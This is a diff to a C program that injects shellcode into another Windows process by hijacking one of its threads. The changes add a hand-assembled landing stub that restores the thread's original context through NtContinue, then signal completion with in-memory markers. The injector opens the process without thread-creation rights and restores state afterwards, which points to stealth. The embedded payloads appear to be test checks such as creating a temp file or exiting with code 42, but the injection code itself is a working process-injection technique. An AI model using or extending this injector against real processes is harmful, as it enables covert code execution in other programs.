@@ -35,6 +35,7 @@
 #include <stdlib.h>
 #include <string.h>
 #include <wchar.h>
+#include <stdint.h>
 
 #include "embedded_shellcodes.h"
 
@@ -43,6 +44,8 @@
 #define REMOTE_STACK_SIZE       0x4000
 #define RESTORE_SETTLE_MS       200
 #define COMPLETION_MARKER       0x4A484B31UL
+#define RESTORED_MARKER         0x4A484B32UL
+#define LANDING_STUB_OFFSET     0x200
 
 #ifndef NT_SUCCESS
 #define NT_SUCCESS(Status) (((NTSTATUS)(Status)) >= 0)
@@ -570,6 +573,35 @@ static size_t build_restore_stub(BYTE *stub, ULONG_PTR marker_addr,
     return off;
 }
 
+/* Landing stub entered via NtContinue with all original registers/flags
+ * restored. It records RESTORED_MARKER without touching registers or flags,
+ * then jumps to the original RIP. The injector waits for this marker before
+ * freeing the restore-stub context/stack/shellcode allocations. */
+static size_t build_landing_stub(BYTE *stub, ULONG_PTR landing_addr,
+                                 ULONG_PTR restored_marker_addr,
+                                 ULONGLONG orig_rip)
+{
+    size_t off = 0;
+    int i;
+    int32_t disp;
+
+    /* mov dword ptr [rip+disp32], RESTORED_MARKER */
+    stub[off++] = 0xC7;
+    stub[off++] = 0x05;
+    disp = (int32_t)((ULONGLONG)restored_marker_addr - ((ULONGLONG)landing_addr + off + 8));
+    emit_u32le(stub, &off, (DWORD)disp);
+    emit_u32le(stub, &off, RESTORED_MARKER);
+
+    /* jmp qword ptr [rip+0]; dq orig_rip */
+    stub[off++] = 0xFF;
+    stub[off++] = 0x25;
+    emit_u32le(stub, &off, 0);
+    for (i = 0; i < 8; i++) {
+        stub[off++] = (BYTE)((orig_rip >> (i * 8)) & 0xFF);
+    }
+    return off;
+}
+
 static BOOL build_temp_file_path(WCHAR *path, size_t cch, DWORD pid)
 {
     WCHAR temp_dir[MAX_PATH + 1];
@@ -581,8 +613,9 @@ static BOOL build_temp_file_path(WCHAR *path, size_t cch, DWORD pid)
     return TRUE;
 }
 
-static BOOL wait_for_completion_marker(HANDLE h_proc, LPVOID remote_marker,
-                                       DWORD timeout_ms, int *process_exited_out)
+static BOOL wait_for_marker(HANDLE h_proc, LPVOID remote_marker,
+                            DWORD marker_value, DWORD timeout_ms,
+                            int *process_exited_out)
 {
     ULONGLONG deadline = GetTickCount64() + (ULONGLONG)timeout_ms;
 
@@ -590,7 +623,7 @@ static BOOL wait_for_completion_marker(HANDLE h_proc, LPVOID remote_marker,
         DWORD marker = 0;
         SIZE_T rd = 0;
         if (ReadProcessMemory(h_proc, remote_marker, &marker, sizeof(marker), &rd) &&
-            rd == sizeof(marker) && marker == COMPLETION_MARKER) {
+            rd == sizeof(marker) && marker == marker_value) {
             return TRUE;
         }
         if (WaitForSingleObject(h_proc, 0) == WAIT_OBJECT_0) {
@@ -630,6 +663,7 @@ int main(int argc, char **argv)
     LPVOID remote_sc = NULL;
     LPVOID remote_ctx = NULL;
     LPVOID remote_marker = NULL;
+    LPVOID remote_marker2 = NULL;
     LPVOID remote_stack = NULL;
     LPVOID remote_stub = NULL;
     SIZE_T written = 0;
@@ -648,6 +682,7 @@ int main(int argc, char **argv)
     int context_hijacked = 0;
     int resumed = 0;
     int safe_to_free = 0;
+    int free_payload = 0;
     int process_exited = 0;
     DWORD process_code = 0;
 
@@ -768,6 +803,19 @@ int main(int argc, char **argv)
                "(select with --thread-id TID)\n", (unsigned long)target_pid);
         printf("[*] required access: PROCESS_VM_OPERATION|PROCESS_VM_WRITE|PROCESS_VM_READ and "
                "THREAD_GET_CONTEXT|THREAD_SET_CONTEXT|THREAD_SUSPEND_RESUME\n");
+    }
+
+    /* Remove any stale side-effect marker so verification cannot false-pass. */
+    if (result_check && strcmp(result_check, "create_temp_file") == 0) {
+        WCHAR stale[MAX_PATH + 64];
+        if (build_temp_file_path(stale, sizeof(stale) / sizeof(stale[0]), target_pid)) {
+            if (DeleteFileW(stale)) {
+                printf("[*] removed pre-existing temp marker %ls\n", stale);
+            }
+        } else {
+            fprintf(stderr, "[-] GetTempPathW failed; cannot verify create_temp_file\n");
+            goto cleanup;
+        }
     }
 
     /* 1. OpenProcess (note: PROCESS_CREATE_THREAD is not requested). */
@@ -899,15 +947,16 @@ int main(int argc, char **argv)
         goto cleanup;
     }
     remote_marker = (LPVOID)((BYTE *)remote_ctx + ((sizeof(CONTEXT) + 15) & ~(size_t)15));
-    printf("[+] VirtualAllocEx context: 0x%p (saved CONTEXT), marker=0x%p\n",
-           remote_ctx, remote_marker);
+    remote_marker2 = (LPVOID)((BYTE *)remote_marker + sizeof(DWORD));
+    printf("[+] VirtualAllocEx context: 0x%p (saved CONTEXT), marker=0x%p, marker2=0x%p\n",
+           remote_ctx, remote_marker, remote_marker2);
 
     {
-        DWORD zero_marker = 0;
-        if (!WriteProcessMemory(h_proc, remote_marker, &zero_marker,
-                                sizeof(zero_marker), &written) ||
-            written != sizeof(zero_marker)) {
-            fprintf(stderr, "[-] WriteProcessMemory(marker) failed (error %lu)\n", GetLastError());
+        DWORD zero_markers[2] = { 0, 0 };
+        if (!WriteProcessMemory(h_proc, remote_marker, zero_markers,
+                                sizeof(zero_markers), &written) ||
+            written != sizeof(zero_markers)) {
+            fprintf(stderr, "[-] WriteProcessMemory(markers) failed (error %lu)\n", GetLastError());
             goto cleanup;
         }
     }
@@ -940,12 +989,7 @@ int main(int argc, char **argv)
                     GetLastError(), (unsigned long)written, (unsigned long)stub_len);
             goto cleanup;
         }
-        if (!VirtualProtectEx(h_proc, remote_stub, 0x1000,
-                              PAGE_EXECUTE_READ, &old_protect)) {
-            fprintf(stderr, "[-] VirtualProtectEx(stub) failed (error %lu)\n", GetLastError());
-            goto cleanup;
-        }
-        printf("[+] remote restore stub: 0x%p (%lu bytes, RW -> RX) -> NtContinue(0x%p)\n",
+        printf("[+] remote restore stub: 0x%p (%lu bytes) -> NtContinue(0x%p)\n",
                remote_stub, (unsigned long)stub_len,
                (void *)(ULONG_PTR)remote_ntcontinue);
     }
@@ -989,15 +1033,43 @@ int main(int argc, char **argv)
            (void *)(ULONG_PTR)orig_ctx.Rip, (void *)(ULONG_PTR)orig_ctx.Rsp,
            (unsigned long)orig_ctx.EFlags);
 
-    /* Save the original context remotely for the restore stub's NtContinue. */
-    if (!WriteProcessMemory(h_proc, remote_ctx, &orig_ctx, sizeof(orig_ctx), &written) ||
-        written != sizeof(orig_ctx)) {
-        fprintf(stderr, "[-] WriteProcessMemory(original CONTEXT) failed (error %lu)\n",
-                GetLastError());
-        goto cleanup;
+    /* Save a copy of the original context remotely whose RIP enters a landing
+     * stub after NtContinue restores all original registers/flags. The landing
+     * stub records RESTORED_MARKER and jumps to the original RIP, so the
+     * injector can free the restore-stub allocations without racing a thread
+     * still preempted inside NtContinue. */
+    {
+        CONTEXT restore_ctx = orig_ctx;
+        ULONG_PTR landing_addr = (ULONG_PTR)remote_stub + LANDING_STUB_OFFSET;
+        BYTE landing_code[64];
+        size_t landing_len;
+
+        restore_ctx.Rip = (DWORD64)landing_addr;
+        landing_len = build_landing_stub(landing_code, landing_addr,
+                                         (ULONG_PTR)remote_marker2,
+                                         (ULONGLONG)orig_ctx.Rip);
+        if (!WriteProcessMemory(h_proc, (LPVOID)landing_addr, landing_code,
+                                landing_len, &written) || written != landing_len) {
+            fprintf(stderr, "[-] WriteProcessMemory(landing stub) failed (error %lu)\n",
+                    GetLastError());
+            goto cleanup;
+        }
+        if (!WriteProcessMemory(h_proc, remote_ctx, &restore_ctx, sizeof(restore_ctx),
+                                &written) || written != sizeof(restore_ctx)) {
+            fprintf(stderr, "[-] WriteProcessMemory(original CONTEXT) failed (error %lu)\n",
+                    GetLastError());
+            goto cleanup;
+        }
+        if (!VirtualProtectEx(h_proc, remote_stub, 0x1000,
+                              PAGE_EXECUTE_READ, &old_protect)) {
+            fprintf(stderr, "[-] VirtualProtectEx(stub) failed (error %lu)\n", GetLastError());
+            goto cleanup;
+        }
+        printf("[+] wrote restore CONTEXT to 0x%p (RIP -> landing stub 0x%p) and landing stub "
+               "(%lu bytes, RW -> RX) targeting original RIP 0x%p\n",
+               remote_ctx, (void *)landing_addr, (unsigned long)landing_len,
+               (void *)(ULONG_PTR)orig_ctx.Rip);
     }
-    printf("[+] wrote original CONTEXT to 0x%p (%lu bytes)\n",
-           remote_ctx, (unsigned long)sizeof(orig_ctx));
 
     /* Build the crafted remote stack: shellcode entry RSP must be 16-byte
      * aligned minus 8 (normal x64 function-entry alignment after a call), with
@@ -1069,8 +1141,8 @@ int main(int argc, char **argv)
         printf("[+] verified target terminated by hijacked thread payload with exit code 42\n");
     } else {
         int exited_during_wait = 0;
-        if (!wait_for_completion_marker(h_proc, remote_marker, timeout_ms,
-                                        &exited_during_wait)) {
+        if (!wait_for_marker(h_proc, remote_marker, COMPLETION_MARKER, timeout_ms,
+                             &exited_during_wait)) {
             if (exited_during_wait) {
                 process_exited = 1;
                 GetExitCodeProcess(h_proc, &process_code);
@@ -1084,13 +1156,30 @@ int main(int argc, char **argv)
             }
             goto cleanup;
         }
-        printf("[+] restore stub ran: completion marker 0x%08lx written; NtContinue restoring "
-               "original context\n", (unsigned long)COMPLETION_MARKER);
+        printf("[+] restore stub ran: completion marker 0x%08lx written; waiting for "
+               "NtContinue landing restore marker\n", (unsigned long)COMPLETION_MARKER);
 
-        /* Give NtContinue time to restore the context before freeing the
-         * remote CONTEXT/stack/stub/shellcode allocations. */
+        exited_during_wait = 0;
+        if (!wait_for_marker(h_proc, remote_marker2, RESTORED_MARKER, timeout_ms,
+                             &exited_during_wait)) {
+            if (exited_during_wait) {
+                process_exited = 1;
+                GetExitCodeProcess(h_proc, &process_code);
+                fprintf(stderr, "[-] target process exited before restore marker "
+                        "(exit code %lu)\n", (unsigned long)process_code);
+            } else {
+                fprintf(stderr, "[-] NtContinue landing restore marker not observed within "
+                        "%lu ms; leaving remote allocations in place\n",
+                        (unsigned long)timeout_ms);
+            }
+            goto cleanup;
+        }
+        printf("[+] landing stub ran: restore marker 0x%08lx written; original context restored\n",
+               (unsigned long)RESTORED_MARKER);
+        free_payload = 1;
+
+        /* Landing stub is a few bytes past NtContinue; brief settle only. */
         Sleep(RESTORE_SETTLE_MS);
-        safe_to_free = 1;
 
         if (WaitForSingleObject(h_proc, 0) == WAIT_OBJECT_0) {
             process_exited = 1;
@@ -1099,6 +1188,11 @@ int main(int argc, char **argv)
                    (unsigned long)process_code);
         } else {
             printf("[+] target process still running; original context restored\n");
+        }
+        if (process_exited && result_check && strcmp(result_check, "exit_error") != 0) {
+            fprintf(stderr, "[-] target exited unexpectedly after restore during %s "
+                    "(exit code=%lu)\n", result_check, (unsigned long)process_code);
+            goto cleanup;
         }
 
         if (result_check && strcmp(result_check, "create_temp_file") == 0) {
@@ -1147,7 +1241,7 @@ cleanup:
     }
 
     if (h_proc && !process_exited) {
-        if (safe_to_free) {
+        if (safe_to_free || free_payload) {
             if (remote_sc) {
                 VirtualFreeEx(h_proc, remote_sc, 0, MEM_RELEASE);
             }
@@ -1157,10 +1251,19 @@ cleanup:
             if (remote_stack) {
                 VirtualFreeEx(h_proc, remote_stack, 0, MEM_RELEASE);
             }
+            remote_sc = NULL;
+            remote_ctx = NULL;
+            remote_stack = NULL;
+        }
+        if (safe_to_free) {
             if (remote_stub) {
                 VirtualFreeEx(h_proc, remote_stub, 0, MEM_RELEASE);
+                remote_stub = NULL;
             }
             printf("[+] cleanup: remote allocations freed\n");
+        } else if (free_payload) {
+            printf("[*] cleanup: leaving landing/restore stub page 0x%p in target "
+                   "(may still hold the landing jump)\n", remote_stub);
         } else if (remote_sc || remote_ctx || remote_stack || remote_stub) {
             printf("[*] cleanup: leaving remote allocations in target "
                    "(hijacked thread may still reference them)\n");
